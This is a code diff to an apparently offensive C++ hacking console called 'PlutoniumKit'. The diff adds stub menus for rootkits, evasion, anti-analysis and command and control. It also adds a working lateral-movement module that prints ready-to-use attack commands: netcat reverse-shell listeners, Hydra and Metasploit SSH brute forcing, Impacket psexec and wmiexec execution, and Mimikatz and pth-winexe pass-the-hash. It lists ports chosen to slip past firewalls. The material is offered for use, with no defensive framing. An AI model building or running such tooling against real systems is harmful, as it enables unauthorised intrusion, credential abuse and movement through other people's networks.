@@ -15,8 +15,9 @@
 #include <fstream>
 #include <algorithm>  
 #include <climits>    
-#include <dirent.h>    // Add this
-#include <cstring>     // Add this
+#include <dirent.h>
+#include <cstring>
+#include <atomic>          
 
 class PlutoniumBanner {
 public:
@@ -516,11 +517,419 @@ public:
     }
 };
 
+// Define Neutron Flux class (Memory Manipulation)
+class NeutronFlux {
+public:
+    void displayMenu() {
+        std::cout << "\n╔══════════════════════════════════════╗\n";
+        std::cout << "║          NEUTRON FLUX               ║\n";
+        std::cout << "║      Memory Manipulation Engine     ║\n";
+        std::cout << "╚══════════════════════════════════════╝\n";
+        std::cout << "[1] Process memory dump\n";
+        std::cout << "[2] Search memory patterns\n";
+        std::cout << "[3] Edit process memory\n";
+        std::cout << "[4] Hook function calls\n";
+        std::cout << "[0] Back to main menu\n";
+        std::cout << "\nChoice: ";
+    }
+    
+    void run() {
+        displayMenu();
+        std::cout << "\n[*] Module under development...\n";
+        std::this_thread::sleep_for(std::chrono::seconds(1));
+    }
+};
+
+// Define HalfLifeDecay class (Stealth & Evasion)
+class HalfLifeDecay {
+public:
+    void displayMenu() {
+        std::cout << "\n╔══════════════════════════════════════╗\n";
+        std::cout << "║         HALF-LIFE DECAY             ║\n";
+        std::cout << "║      Stealth & Evasion Techniques   ║\n";
+        std::cout << "╚══════════════════════════════════════╝\n";
+        std::cout << "[1] Anti-debugging techniques\n";
+        std::cout << "[2] Process hiding\n";
+        std::cout << "[3] Network traffic obfuscation\n";
+        std::cout << "[4] Rootkit functionality\n";
+        std::cout << "[0] Back to main menu\n";
+        std::cout << "\nChoice: ";
+    }
+    
+    void run() {
+        displayMenu();
+        std::cout << "\n[*] Module under development...\n";
+        std::this_thread::sleep_for(std::chrono::seconds(1));
+    }
+};
+
+// Define IsotopeLibrary class (Exploit Database)
+class IsotopeLibrary {
+private:
+    ExploitFramework exploitFramework;
+    
+public:
+    void displayMenu() {
+        std::cout << "\n╔══════════════════════════════════════╗\n";
+        std::cout << "║         ISOTOPE LIBRARY             ║\n";
+        std::cout << "║      Exploit Database & Payloads    ║\n";
+        std::cout << "╚══════════════════════════════════════╝\n";
+        std::cout << "[1] Browse exploits\n";
+        std::cout << "[2] Search by CVE\n";
+        std::cout << "[3] Search by platform\n";
+        std::cout << "[4] Generate exploit payload\n";
+        std::cout << "[0] Back to main menu\n";
+        std::cout << "\nChoice: ";
+    }
+    
+    void run() {
+        while (true) {
+            displayMenu();
+            int choice;
+            std::cin >> choice;
+            
+            switch (choice) {
+                case 0:
+                    return;
+                case 1:
+                    exploitFramework.run();
+                    break;
+                default:
+                    std::cout << "\n[*] Feature under development...\n";
+                    std::this_thread::sleep_for(std::chrono::seconds(1));
+            }
+        }
+    }
+};
+
+// Define RadiationShield class (Anti-debug & Anti-analysis)
+class RadiationShield {
+public:
+    void displayMenu() {
+        std::cout << "\n╔══════════════════════════════════════╗\n";
+        std::cout << "║         RADIATION SHIELD            ║\n";
+        std::cout << "║      Anti-debug & Anti-analysis     ║\n";
+        std::cout << "╚══════════════════════════════════════╝\n";
+        std::cout << "[1] Detect debugging\n";
+        std::cout << "[2] Detect virtualization\n";
+        std::cout << "[3] Anti-hooking techniques\n";
+        std::cout << "[4] Code obfuscation\n";
+        std::cout << "[0] Back to main menu\n";
+        std::cout << "\nChoice: ";
+    }
+    
+    void run() {
+        displayMenu();
+        std::cout << "\n[*] Module under development...\n";
+        std::this_thread::sleep_for(std::chrono::seconds(1));
+    }
+};
+
+class LateralMovementToolkit {
+private:
+    std::atomic<bool> listening;
+    int currentPort;
+    
+public:
+    LateralMovementToolkit() : listening(false), currentPort(4444) {}
+    
+    void startListener(int port = 4444) {
+        if (listening.load()) {
+            std::cout << "[-] Already listening on port " << currentPort << "\n";
+            return;
+        }
+        
+        currentPort = port;
+        listening.store(true);
+        
+        std::cout << "\n══════════════════════════════════════════\n";
+        std::cout << "   LISTENER STARTED - PORT " << port << "\n";
+        std::cout << "══════════════════════════════════════════\n";
+        std::cout << "[*] Run this command in another terminal:\n";
+        std::cout << "    nc -lvnp " << port << "\n\n";
+        std::cout << "[*] For persistent listener (auto-restart):\n";
+        std::cout << "    while true; do nc -lvnp " << port << "; done\n";
+        std::cout << "══════════════════════════════════════════\n";
+    }
+    
+    void stopListener() {
+        if (listening.load()) {
+            listening.store(false);
+            std::cout << "[*] Listener stopped (port " << currentPort << ")\n";
+        } else {
+            std::cout << "[-] No active listener\n";
+        }
+    }
+    
+    bool isListening() const {
+        return listening.load();
+    }
+    
+    void showListenerInfo() {
+        std::cout << "\n══════════════════════════════════════════\n";
+        std::cout << "        LISTENER STATUS\n";
+        std::cout << "══════════════════════════════════════════\n";
+        
+        if (listening.load()) {
+            std::cout << "[+] ACTIVE on port " << currentPort << "\n";
+            std::cout << "[*] Command: nc -lvnp " << currentPort << "\n";
+        } else {
+            std::cout << "[-] INACTIVE\n";
+            std::cout << "[*] Last port: " << currentPort << "\n";
+        }
+        std::cout << "══════════════════════════════════════════\n";
+    }
+    
+    void generateConnectionCommand() {
+        int port;
+        std::cout << "Enter port number: ";
+        std::cin >> port;
+        
+        if (port <= 0 || port > 65535) {
+            std::cout << "[-] Invalid port number\n";
+            return;
+        }
+        
+        std::cout << "\n══════════════════════════════════════════\n";
+        std::cout << "        CONNECTION COMMANDS\n";
+        std::cout << "══════════════════════════════════════════\n";
+        
+        std::cout << "\n[1] Basic listener:\n";
+        std::cout << "    nc -lvnp " << port << "\n";
+        
+        std::cout << "\n[2] Persistent (auto-restart):\n";
+        std::cout << "    while true; do nc -lvnp " << port << "; done\n";
+        
+        std::cout << "\n[3] With logging:\n";
+        std::cout << "    nc -lvnp " << port << " 2>&1 | tee connection.log\n";
+        
+        std::cout << "\n══════════════════════════════════════════\n";
+    }
+    
+    void showCommonPorts() {
+        std::cout << "\n══════════════════════════════════════════\n";
+        std::cout << "        COMMON PORTS REFERENCE\n";
+        std::cout << "══════════════════════════════════════════\n";
+        std::cout << " 4444  - Default Metasploit/Meterpreter\n";
+        std::cout << " 8080  - Common alternative HTTP\n";
+        std::cout << " 443   - HTTPS (often bypasses firewalls)\n";
+        std::cout << " 53    - DNS (often allowed outbound)\n";
+        std::cout << " 80    - HTTP (common web port)\n";
+        std::cout << " 22    - SSH (if you want to look legit)\n";
+        std::cout << " 3389  - RDP (Windows remote desktop)\n";
+        std::cout << "\n[*] Use ports >1024 to avoid root privilege\n";
+        std::cout << "[*] Ports 1-1024 require sudo/root\n";
+        std::cout << "══════════════════════════════════════════\n";
+    }
+    
+    void sshBruteForce() {
+        std::cout << "\n══════════════════════════════════════════\n";
+        std::cout << "        SSH BRUTE FORCE TOOL\n";
+        std::cout << "══════════════════════════════════════════\n";
+        
+        std::string target, userlist, passlist;
+        std::cout << "Target IP: ";
+        std::cin >> target;
+        std::cout << "Username list file: ";
+        std::cin >> userlist;
+        std::cout << "Password list file: ";
+        std::cin >> passlist;
+        
+        std::cout << "\n[*] Example command:\n";
+        std::cout << "    hydra -L " << userlist << " -P " << passlist 
+                  << " " << target << " ssh\n";
+        std::cout << "\n[*] Or with Metasploit:\n";
+        std::cout << "    use auxiliary/scanner/ssh/ssh_login\n";
+        std::cout << "    set RHOSTS " << target << "\n";
+        std::cout << "    set USER_FILE " << userlist << "\n";
+        std::cout << "    set PASS_FILE " << passlist << "\n";
+        std::cout << "    run\n";
+        std::cout << "══════════════════════════════════════════\n";
+    }
+    
+    void psexecTool() {
+        std::cout << "\n══════════════════════════════════════════\n";
+        std::cout << "        PSExec LATERAL MOVEMENT\n";
+        std::cout << "══════════════════════════════════════════\n";
+        
+        std::string target, user, pass, command;
+        std::cout << "Target IP/Hostname: ";
+        std::cin >> target;
+        std::cout << "Username: ";
+        std::cin >> user;
+        std::cout << "Password: ";
+        std::cin >> pass;
+        std::cout << "Command to execute: ";
+        std::cin.ignore();
+        std::getline(std::cin, command);
+        
+        std::cout << "\n[*] Using psexec.py (Impacket):\n";
+        std::cout << "    psexec.py " << user << ":" << pass << "@" 
+                  << target << " \"" << command << "\"\n";
+        
+        std::cout << "\n[*] Using Metasploit PSExec:\n";
+        std::cout << "    use exploit/windows/smb/psexec\n";
+        std::cout << "    set RHOST " << target << "\n";
+        std::cout << "    set SMBUser " << user << "\n";
+        std::cout << "    set SMBPass " << pass << "\n";
+        std::cout << "    exploit\n";
+        std::cout << "══════════════════════════════════════════\n";
+    }
+    
+    void wmiExecution() {
+        std::cout << "\n══════════════════════════════════════════\n";
+        std::cout << "        WMI EXECUTION TOOL\n";
+        std::cout << "══════════════════════════════════════════\n";
+        
+        std::cout << "[*] Using wmiexec.py (Impacket):\n";
+        std::cout << "    wmiexec.py DOMAIN/USER:PASSWORD@TARGET 'command'\n\n";
+        
+        std::cout << "[*] Using Metasploit:\n";
+        std::cout << "    use exploit/windows/winrm/winrm_script_exec\n";
+        std::cout << "    set RHOSTS TARGET\n";
+        std::cout << "    set USERNAME USER\n";
+        std::cout << "    set PASSWORD PASSWORD\n";
+        std::cout << "    set SCRIPT /path/to/script.ps1\n";
+        std::cout << "    exploit\n";
+        std::cout << "══════════════════════════════════════════\n";
+    }
+    
+    void passTheHash() {
+        std::cout << "\n══════════════════════════════════════════\n";
+        std::cout << "        PASS-THE-HASH ATTACK\n";
+        std::cout << "══════════════════════════════════════════\n";
+        
+        std::cout << "[*] Using pth-winexe:\n";
+        std::cout << "    pth-winexe -U DOMAIN/USER%HASH //TARGET cmd\n\n";
+        
+        std::cout << "[*] Using Mimikatz (Windows):\n";
+        std::cout << "    sekurlsa::pth /user:USER /domain:DOMAIN /ntlm:HASH\n\n";
+        
+        std::cout << "[*] Using Metasploit PSExec with Hash:\n";
+        std::cout << "    use exploit/windows/smb/psexec\n";
+        std::cout << "    set RHOST TARGET\n";
+        std::cout << "    set SMBUser USER\n";
+        std::cout << "    set SMBPass HASH:HASH\n";
+        std::cout << "    exploit\n";
+        std::cout << "══════════════════════════════════════════\n";
+    }
+    
+    void displayMenu() {
+        std::cout << "\n╔══════════════════════════════════════╗\n";
+        std::cout << "║      LATERAL MOVEMENT TOOLKIT       ║\n";
+        std::cout << "║         Chain Reaction              ║\n";
+        std::cout << "╚══════════════════════════════════════╝\n";
+        
+        std::cout << "[1] Start listener\n";
+        std::cout << "[2] Stop listener\n";
+        std::cout << "[3] Show listener status\n";
+        std::cout << "[4] Generate connection command\n";
+        std::cout << "[5] Common ports reference\n";
+        std::cout << "[6] SSH brute force\n";
+        std::cout << "[7] PSExec execution\n";
+        std::cout << "[8] WMI execution\n";
+        std::cout << "[9] Pass-the-hash attack\n";
+        std::cout << "[0] Back to main menu\n";
+        std::cout << "\nChoice: ";
+    }
+    
+    void run() {
+        while (true) {
+            displayMenu();
+            
+            int choice;
+            std::cin >> choice;
+            
+            switch (choice) {
+                case 0:
+                    return;
+                    
+                case 1: {
+                    int port;
+                    std::cout << "Enter port to listen on (default 4444): ";
+                    std::cin >> port;
+                    if (port <= 0) port = 4444;
+                    startListener(port);
+                    break;
+                }
+                    
+                case 2:
+                    stopListener();
+                    break;
+                    
+                case 3:
+                    showListenerInfo();
+                    break;
+                
+                case 4:
+                    generateConnectionCommand();
+                    break;
+
+                case 5:
+                    showCommonPorts();
+                    break;
+                    
+                case 6:
+                    sshBruteForce();
+                    break;
+                    
+                case 7:
+                    psexecTool();
+                    break;
+                    
+                case 8:
+                    wmiExecution();
+                    break;
+                    
+                case 9:
+                    passTheHash();
+                    break;
+                    
+                default:
+                    std::cout << "[-] Invalid choice\n";
+            }
+            
+            std::cout << "\nPress Enter to continue...";
+            std::cin.ignore();
+            std::cin.get();
+        }
+    }
+};
+
+// Define ReactorCore class (Command & Control)
+class ReactorCore {
+public:
+    void displayMenu() {
+        std::cout << "\n╔══════════════════════════════════════╗\n";
+        std::cout << "║           REACTOR CORE              ║\n";
+        std::cout << "║      Command & Control Center       ║\n";
+        std::cout << "╚══════════════════════════════════════╝\n";
+        std::cout << "[1] Manage listeners\n";
+        std::cout << "[2] Manage agents\n";
+        std::cout << "[3] Task agents\n";
+        std::cout << "[4] View results\n";
+        std::cout << "[0] Back to main menu\n";
+        std::cout << "\nChoice: ";
+    }
+    
+    void run() {
+        displayMenu();
+        std::cout << "\n[*] Module under development...\n";
+        std::this_thread::sleep_for(std::chrono::seconds(1));
+    }
+};
+
 class PlutoniumKit {
 private:
     ExploitFramework exploitFramework;
     CriticalMass payloadGenerator;
-    FissionInjector fissionInjector;  // Add this
+    FissionInjector fissionInjector;
+    NeutronFlux neutronFlux;
+    LateralMovementToolkit lateralMovement;
+    HalfLifeDecay halfLifeDecay;
+    ReactorCore reactorCore;
+    IsotopeLibrary isotopeLibrary;
+    RadiationShield radiationShield;
     
 public:
     void run() {
@@ -535,15 +944,45 @@ public:
             switch (choice) {
                 case 0:
                     std::cout << "\n[*] Emergency shutdown initiated...\n";
+                    std::cout << "[*] Cleaning up...\n";
+                    std::this_thread::sleep_for(std::chrono::seconds(1));
+                    std::cout << "[*] Shutdown complete.\n";
                     return;
-                case 1:  // Fission Injector
+                    
+                case 1:
                     fissionInjector.run();
                     break;
-                case 3:  // Critical Mass (payload generator)
+                    
+                case 2:
+                    neutronFlux.run();
+                    break;
+                    
+                case 3:
                     payloadGenerator.run();
                     break;
+                    
+                case 4:
+                    lateralMovement.run();
+                    break;
+                    
+                case 5:
+                    halfLifeDecay.run();
+                    break;
+                    
+                case 6:
+                    reactorCore.run();
+                    break;
+                    
+                case 7:
+                    isotopeLibrary.run();
+                    break;
+                    
+                case 8:
+                    radiationShield.run();
+                    break;
+                    
                 default:
-                    std::cout << "\n[*] Module not implemented yet\n";
+                    std::cout << "\n[-] Invalid selection. Please choose 0-8.\n";
                     std::this_thread::sleep_for(std::chrono::seconds(1));
             }
         }
